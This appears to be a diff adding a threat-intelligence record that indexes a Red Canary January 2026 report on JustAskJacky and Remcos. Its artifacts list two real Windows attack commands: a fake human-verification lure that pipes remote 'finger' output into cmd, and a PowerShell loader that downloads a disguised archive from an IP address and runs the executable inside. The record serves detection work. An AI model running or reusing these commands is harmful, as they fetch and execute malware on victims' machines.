@@ -1,0 +1,28 @@
+{
+ "id": "2026-01-22-red-canary-intelligence-insights-january-2026",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: January 2026",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-january-2026/",
+ "published": "2026-01-22",
+ "summary": "JustAskJacky’s journey continues and Remcos, a RMM tool, debuts in this month’s edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\Windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe' Start-Process cmd -ArgumentList '/c finger Galo@91.193.19.108 | cmd' -WindowStyle Hidden; ' Verify you are human--press ENTER '",
+   "program": "powershell.exe",
+   "section": "Rogue RMM: Remcos's rise"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -NoProfile -Command '$rand = 458721; $data = \\'C:\\Users\\username\\AppData\\Local\\'; $ZXJQLMPTVRAYWGUK = Join-Path $data $rand; curl -s -L -o \\'$ZXJQLMPTVRAYWGUK.pdf\\' 79.141.172.212/tcp; mkdir \\'$ZXJQLMPTVRAYWGUK\\'; tar -xf \\'$ZXJQLMPTVRAYWGUK.pdf\\' -C \\'$ZXJQLMPTVRAYWGUK\\'; $exePath = \\'$ZXJQLMPTVRAYWGUK\\intelbq.exe\\'; Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine = \\'`\\'$exePath`\\'\\'}; '",
+   "program": "powershell.exe",
+   "section": "Rogue RMM: Remcos's rise"
+  }
+ ]
+}
